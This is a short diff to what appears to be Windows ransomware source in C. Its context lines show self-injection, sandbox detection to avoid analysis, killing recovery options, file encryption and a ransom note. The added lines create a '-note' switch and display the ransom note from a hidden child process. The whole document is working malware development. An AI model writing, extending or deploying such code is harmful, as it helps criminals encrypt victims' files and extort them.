@@ -837,6 +837,8 @@ int _sandbox(void);
 int _is_forced(void);
 void _kill_recovery(void);
 void entry() {
+    { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
+      if (argz_option(na, av, L"note")) { _announce(ransom_note, NOTE_FILE_NAME); ExitProcess(0); } }
     if (!_is_injected() && _inject_self()) ExitProcess(0);
     if (!_is_forced() && _sandbox()) ExitProcess(0);
     ECRYPT_init();
@@ -963,7 +965,11 @@ void entry() {
                 }
             }
             _mark_done();
-            _announce(ransom_note, NOTE_FILE_NAME);
+    { WCHAR self[1024]; GetModuleFileNameW(0, self, 1024);
+      WCHAR cl[1200]; lstrcpyW(cl, self); lstrcatW(cl, L" -note");
+      STARTUPINFOW si; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
+      PROCESS_INFORMATION pi;
+      if (CreateProcessW(0, cl, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) { CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } }
 
         end:;
             for (int i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
